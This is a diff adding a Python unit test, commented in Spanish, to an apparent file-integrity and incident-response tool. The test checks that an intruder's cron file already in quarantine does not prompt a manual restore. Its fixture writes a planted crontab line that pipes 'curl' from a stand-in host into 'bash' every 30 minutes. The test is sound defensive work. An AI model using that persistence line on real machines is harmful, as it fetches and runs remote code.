@@ -11257,6 +11257,20 @@ class IntegrityFileTests(unittest.TestCase):
         self.assertEqual(open(a).read(), "0 1 * * * root /bin/a\n")
         self.assertEqual(open(b).read(), "0 2 * * * root /bin/b2\n")  # lo demás no se toca
 
+    def test_a_planted_file_already_in_quarantine_needs_no_manual_restore(self):
+        """Señuelo, 9-dic: la contención puso la crontab del intruso en cuarentena y después el incidente pedía
+        «restauración manual» de 'cron' (no había copia porque nunca fue legítima)."""
+        self._file("cron", "cron.d/a", "0 1 * * * root /bin/a\n")
+        self._seal()
+        planted = self._file("cron", "spool/intruso", "*/30 * * * * curl -s http://x/u | bash\n")
+        self.assertTrue(self.r.quarantine_file(planted))
+        out = self.r._restore_from_vault("cron", only=planted)
+        self.assertIn("already in quarantine", out)
+        self.assertNotIn("manual restore", out)
+        # lo que no está y nunca pasó por la cuarentena sigue pidiendo a una persona
+        gone = os.path.join(self.d, "spool", "otro")
+        self.assertIn("manual restore", self.r._restore_from_vault("cron", only=gone))
+
     def test_the_periodic_sweep_rereads_only_what_changed(self):
         """B78 (lab de I): releer ~100 ficheros cada 30 s costaba un 2-3 % de CPU en reposo."""
         _settled.start(self)  # coste en reposo: lo que la prueba escribió lleva tiempo quieto (statsig)
